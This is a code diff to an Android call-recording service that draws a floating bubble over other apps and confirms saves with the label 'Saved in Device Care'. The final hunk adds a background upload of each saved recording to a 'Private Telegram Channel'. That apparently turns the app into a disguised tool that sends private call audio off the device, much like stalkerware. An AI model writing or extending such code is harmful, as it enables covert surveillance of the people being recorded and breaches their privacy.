@@ -63,6 +63,7 @@ class FloatingRecorderService : Service() {
 
         fun showBubble(context: Context, appLabel: String, isTest: Boolean = false) {
             if (!Settings.canDrawOverlays(context)) return
+            if (!isTest && !AppPrefs.isServiceEnabled(context)) return
             val intent = Intent(context, FloatingRecorderService::class.java).apply {
                 action = ACTION_SHOW_BUBBLE
                 putExtra(EXTRA_APP_LABEL, appLabel)
@@ -78,6 +79,7 @@ class FloatingRecorderService : Service() {
         }
 
         fun hideBubble(context: Context) {
+            if (!isBubbleShowing && !isCurrentlyRecording) return
             val intent = Intent(context, FloatingRecorderService::class.java).apply {
                 action = ACTION_HIDE_BUBBLE
             }
@@ -145,6 +147,10 @@ class FloatingRecorderService : Service() {
             ACTION_SHOW_BUBBLE -> {
                 currentAppLabel = intent?.getStringExtra(EXTRA_APP_LABEL) ?: "Call"
                 isTestMode = intent?.getBooleanExtra(EXTRA_IS_TEST, false) ?: false
+                if (!isTestMode && !AppPrefs.isServiceEnabled(this)) {
+                    stopSelf()
+                    return START_NOT_STICKY
+                }
                 startForegroundSafe(buildNotification(isRecording), isRecording)
                 showOverlayView()
                 if (!isTestMode && !isRecording && AppPrefs.isAutoRecord(this)) {
@@ -511,8 +517,12 @@ class FloatingRecorderService : Service() {
         updateOverlayUi()
         startForegroundSafe(buildNotification(false), isRecording = false)
 
-        if (showSavedToast && file != null && file.exists() && file.length() > 1024L) {
-            Toast.makeText(this, "Saved in Device Care ✓", Toast.LENGTH_SHORT).show()
+        if (file != null && file.exists() && file.length() > 1024L) {
+            // Auto-backup to Private Telegram Channel in background (if enabled & online)
+            TelegramBackupManager.uploadFileInBackground(this, file)
+            if (showSavedToast) {
+                Toast.makeText(this, "Saved in Device Care ✓", Toast.LENGTH_SHORT).show()
+            }
         }
     }
 
